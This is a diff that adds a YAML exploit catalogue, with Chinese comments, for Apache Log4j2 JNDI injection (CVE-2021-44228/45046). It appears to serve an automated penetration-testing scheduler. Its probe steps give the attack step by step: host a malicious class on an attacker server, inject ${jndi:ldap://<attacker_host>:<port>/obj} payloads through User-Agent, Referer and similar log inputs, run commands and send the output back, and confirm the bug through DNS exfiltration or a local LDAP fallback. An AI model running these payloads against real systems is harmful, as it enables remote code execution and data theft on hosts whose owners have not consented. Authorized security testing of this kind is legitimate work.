@@ -1,0 +1,203 @@
+# Apache Log4j2 — 利用面集合
+#
+# 展示与 H2 不同的前置形态：
+#   1. log4j_jndi_rce     需要「可控日志内容」+「能出网」，不需要任何 SQL 权限
+#   2. log4j_jndi_lookup 只需能出网（被动触发面，例如日志里出现攻击者可控的 UA）
+#   3. log4j_jndi_local   出网被封时的降级路径：本地 JNDI 资源 / 本地 LDAP
+#
+# 目的是让调度器看到：同一产品不同利用面的前置集合不同，
+# 一次指纹确认会产生多条候选，各自独立 park / ready。
+#
+# ---------------------------------------------------------------------
+# 关于本文件的版本写法（两条线，务必分清）：
+#
+#   A. surface 区间（requires.version.ranges）
+#      = JNDI 查找这个「利用面」在哪些版本存在。
+#      log4j-core 的消息查找从 2.0 起就有，2.15 起被逐步收紧，
+#      2.17.1 起默认不再启用——但「特性存在」与「能否利用」不是一回事。
+#
+#   B. CVE 区间（vulns/*.jsonl 里每条记录自己的 affected_versions）
+#      = 某个 CVE 编号在哪些版本被认定受影响。这三个编号的区间互不相同：
+#        CVE-2021-44228  <2.15.0
+#        CVE-2021-45046  <2.16.0
+#        CVE-2021-45105  <=2.16.0（且是 DoS，不是 RCE）
+#      所以 entry 只能引用编号，编号的区间一律以 vulns/*.jsonl 为准，
+#      同一份文件里不要写第二遍——写两遍就会漂移（本包早期版本正是栽在这）。
+#
+#   A 成立但 B 不成立 → 报告写「log4j-core 存在 JNDI 消息查找」并注明
+#   命中版本无对应 CVE，不要硬套一个编号。
+# =====================================================================
+
+product: log4j2
+product_aliases: [log4j, log4j2, apache log4j, log4j-core]
+
+entries:
+
+  # ------------------------------------------------------------------
+  - entry: log4j_jndi_rce
+    name: Log4j2 JNDI 注入远程加载类执行命令
+    surface: rce
+    # CVE-2021-45105 是递归 DoS，不属于这条 RCE 利用面，不在这里引用。
+    cves: [CVE-2021-44228, CVE-2021-45046]
+    severity_hint: critical
+
+    # 核心前置只有两条：能把内容写进日志、能出网。
+    requires:
+      all_of:
+        - cap: input.log_message
+          scope: asset
+        - cap: net.outbound_http
+          scope: asset
+      any_of: []
+      none_of: []
+      version:
+        product: log4j2
+        ranges: [">=2.0.0"]
+    unknown_version_policy: probe
+
+    detect:
+      - "响应/资源中含 log4j-core 痕迹（org.apache.logging.log4j）"
+      - "报错栈含 JndiLookup / log4j"
+      - "已知受影响组件：Spring Boot 2.x 默认带 log4j-core，Elasticsearch/Logstash 等"
+
+    probe:
+      - id: s1
+        title: 确认组件与版本
+        action: "识别 log4j-core 版本（2.0–2.14.x 属 CVE-2021-44228 区间；2.15.0 属 CVE-2021-45046 区间；2.16 及 2.17.0 主路径已收紧但仍需按配置验证；2.17.1 起默认不再启用消息查找）"
+        expect: "拿到版本号，或明确版本未知"
+      - id: s2
+        title: 准备 JNDI 载荷
+        action: "起一个我方 HTTP 服务托管编译好的恶意类（/evil.class）与 LDAP/远端引用，构造 ${jndi:ldap://<attacker_host>:<port>/obj} 形式的载荷"
+        expect: "载荷类可下载且引用格式正确"
+      - id: s3
+        title: 注入到日志路径
+        action: "把载荷放进可控的日志入口：User-Agent / Referer / X-Forwarded-For / 查询参数 / 用户名等，然后触发一次会写日志的操作（访问任意页面或提交一次请求）"
+        expect: "我方收到来自目标的 LDAP/HTTP 外带请求"
+      - id: s4
+        title: 确认执行
+        action: "让恶意类在目标上执行命令并把结果写回我方（如写文件到 web 目录后访问、或回连 DNS）"
+        expect: "我方收到命令输出或回连记录"
+      - id: s5
+        title: 排除日志回显
+        action: "只提交载荷文本但不触发日志写入，确认无外带请求"
+        expect: "无外带（区分是日志注入生效还是被原样回显）"
+
+    success_criteria:
+      - "我方收到目标因日志内容解析而发起的 JNDI 外带请求"
+      - "载荷类在目标上产生可观测副作用（命令输出回传或回连）"
+
+    grants:
+      - cap: exec.cmd
+        scope: host
+      - cap: net.outbound_http
+        scope: asset
+
+    evidence_template: |
+      载荷位置: <UA / Referer / 参数名>
+      载荷内容: ${jndi:ldap://<attacker_host>:<port>/obj}
+      外带证据: 我方收到来自 <target_ip> 的 <LDAP/HTTP> 请求
+      执行结果: <命令输出>
+      log4j-core 版本: <version_or_unknown>
+      CVE 归因: <按 vulns/*.jsonl 的区间命中哪个编号写哪个；都没命中则写「该版本无对应 CVE」>
+
+    references:
+      - https://nvd.nist.gov/vuln/detail/CVE-2021-44228
+      - https://nvd.nist.gov/vuln/detail/CVE-2021-45046
+      - https://logging.apache.org/log4j/2.x/security.html
+
+  # ------------------------------------------------------------------
+  - entry: log4j_jndi_lookup
+    name: Log4j2 JNDI 查找外带（无需执行即确认）
+    surface: info_leak
+    cves: [CVE-2021-44228]
+    severity_hint: high
+
+    # 降级利用面：出网被封或不允许加载类时，用 DNS/HTTP 外带确认可解析。
+    requires:
+      all_of:
+        - cap: input.log_message
+          scope: asset
+      any_of: []
+      none_of: []
+      version:
+        product: log4j2
+        ranges: [">=2.0.0"]
+    unknown_version_policy: probe
+
+    detect:
+      - "log4j-core 版本受影响"
+
+    probe:
+      - id: s1
+        title: DNS 外带验证
+        action: "提交 ${jndi:dns://<attacker_domain>/x} 形式的载荷到日志入口"
+        expect: "我方 DNS 收到对 <attacker_domain> 的查询"
+      - id: s2
+        title: 负面对照
+        action: "提交不含 ${} 的普通字符串"
+        expect: "无 DNS 查询"
+
+    success_criteria:
+      - "我方 DNS 收到包含本次唯一子域的查询请求"
+
+    grants:
+      - cap: net.outbound_http
+        scope: asset
+
+    evidence_template: |
+      载荷: ${jndi:dns://<attacker_domain>/<unique>}
+      DNS 证据: 我方收到 <unique>.<attacker_domain> 查询
+      log4j-core 版本: <version_or_unknown>
+
+    references:
+      - https://logging.apache.org/log4j/2.x/security.html
+
+  # ------------------------------------------------------------------
+  - entry: log4j_jndi_local
+    name: Log4j2 本地 JNDI 资源降级利用（出网受限时）
+    surface: rce
+    cves: [CVE-2021-44228]
+    severity_hint: high
+
+    # 需要已有本地文件落地能力（file.write/file.upload），
+    # 才能把恶意资源放到目标本地再引用——出网被封时的唯一路径。
+    requires:
+      all_of:
+        - cap: input.log_message
+          scope: asset
+        - cap: file.write
+          scope: host
+      any_of: []
+      none_of: []
+      version:
+        product: log4j2
+        ranges: [">=2.0.0"]
+    unknown_version_policy: probe
+
+    detect:
+      - "log4j-core 版本受影响且目标出网受限"
+
+    probe:
+      - id: s1
+        title: 落地本地资源
+        action: "用已有写文件能力把远端引用指向本地已存在的资源（ldap://127.0.0.1:1389 或本地 http 服务），或把 class 文件写入目标可读目录后以 file:/// 引用"
+        expect: "文件在目标上可读"
+      - id: s2
+        title: 触发加载
+        action: "把本地引用形式的 ${jndi:...} 写入日志"
+        expect: "目标加载该资源（可观测到 LDAP 连接或类加载行为）"
+
+    success_criteria:
+      - "目标加载了本地投递的资源并产生可观测副作用"
+
+    grants:
+      - cap: exec.cmd
+        scope: host
+
+    evidence_template: |
+      本地引用: ${jndi:ldap://127.0.0.1:1389/obj}
+      落地路径: <目标上的路径>
+      加载证据: <LDAP 会话/类加载日志>
+
+    references:
+      - https://logging.apache.org/log4j/2.x/security.html
